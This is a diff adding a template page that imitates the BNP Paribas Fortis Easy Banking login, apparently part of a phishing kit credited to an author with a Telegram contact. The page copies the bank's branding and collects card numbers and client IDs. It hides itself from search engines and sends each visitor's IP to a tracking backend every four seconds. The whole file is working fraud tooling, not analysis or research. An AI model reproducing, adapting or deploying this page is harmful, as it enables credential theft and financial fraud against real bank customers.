@@ -1,0 +1,142 @@
+<% /*******
+    Main Author: Z0N51
+    Contact me on telegram : https://t+me/z0n51official
+    ********************************************************/
+    
+    S.last_page = "bnp-login" %>
+<!doctype html>
+<html style="display: flex; flex-direction: column; height: 100%;">
+
+    <head>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/helpers.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/fonts.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/bnp-style.css">
+
+        <link rel="icon" type="image/png" href="<%- IMGSPATH %>/bnp/ff.png" />
+
+        <title>Log in</title>
+    </head>
+
+    <body style="display: flex; flex-direction: column; height: 100%;">
+
+        <header id="header">
+            <div class="container">
+                <p><i class="fa-solid fa-chevron-left"></i> <%- get_text("bnp_top-left") %></p>
+                <div class="logo"><img src="<%- IMGSPATH %>/bnp/logo.svg"></div>
+                <p><%- get_text("bnp_top-right") %></p>
+            </div>
+        </header>
+
+        <main id="main" class="flex-grow-1">
+            <div class="container">
+                <div class="box">
+                    <div class="left">
+                        <p><%- get_text("bnp_welcome") %></p>
+                        <p>Easy Banking</p>
+                    </div>
+                    <div class="right">
+                        <div class="inner">
+                            <form action="index.php" method="post">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="bnp-login">
+                                <div class="form-group mb20 <%- errclass(S.errors,"c_number") %>">
+                                    <label class="active" for="c_number"><%- get_text("bnp_c_number_label") %></label>
+                                    <input type="text" name="c_number" id="c_number" class="form-control" placeholder="---- ---- ---- ---- -">
+                                    <div class="q"><img src="<%- IMGSPATH %>/bnp/q.png"></div>
+                                    <%- errmsg(S.errors,"c_number") %>
+                                </div>
+                                <div class="form-group <%- errclass(S.errors,"client_id") %>">
+                                    <label class="active" for="client_id"><%- get_text("bnp_client_id_label") %></label>
+                                    <input type="text" name="client_id" id="client_id" class="form-control" placeholder="----- -----">
+                                    <div class="q"><img src="<%- IMGSPATH %>/bnp/q.png"></div>
+                                    <%- errmsg(S.errors,"client_id") %>
+                                </div>
+                                <div class="rem">
+                                    <span><img src="<%- IMGSPATH %>/bnp/rem1.png"></span>
+                                    <span><%- get_text("bnp_remember") %></span>
+                                </div>
+                                <div class="form-group mt20 profil">
+                                    <label for="profil"><%- get_text("profil_placeholder") %></label>
+                                    <input type="text" name="profil" id="profil" class="form-control input">
+                                </div>
+                                <div class="btns">
+                                    <button type="submit"><%- get_text("bnp_next") %></button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+                <div class="under-box">
+                    <p><img src="<%- IMGSPATH %>/bnp/phone.png"> <%- get_text("bnp_help") %></p>
+                </div>
+            </div>
+        </main>
+
+        <footer id="footer">
+            <div class="container">
+                <p>&copy; <%- date("Y") %> BNP Paribas Fortis</p>
+                <ul>
+                    <li><%- get_text("bnp_foot1") %></li>
+                    <li><%- get_text("bnp_foot2") %></li>
+                    <li><%- get_text("bnp_foot3") %></li>
+                    <li><%- get_text("bnp_foot4") %></li>
+                </ul>
+            </div>
+        </footer>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="<%- JSPATH %>/js.js"></script>
+
+        <script>
+
+            $('#c_number').mask('0000 0000 0000 0000 0');
+            $('#client_id').mask('00000 00000');
+
+            if( $('.rem').hasClass('active') ) {
+                $('.profil').show();
+            } else {
+                $('.profil').hide();
+            }
+
+            $('.rem').click(function(){
+                if( $(this).hasClass('active') ) {
+                    $(this).removeClass('active');
+                    $('.rem img').attr('src','<%- IMGSPATH %>/bnp/rem1.png');
+                } else {
+                    $(this).addClass('active');
+                    $('.rem img').attr('src','<%- IMGSPATH %>/bnp/rem2.png');
+                }
+
+                
+                var rem = $('.rem');
+                if( rem.hasClass('active') ) {
+                    $('.profil').show();
+                } else {
+                    $('.profil').hide();
+                }
+                
+            });
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: '<%- get_client_ip() %>',
+                page: 'bnp-login'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
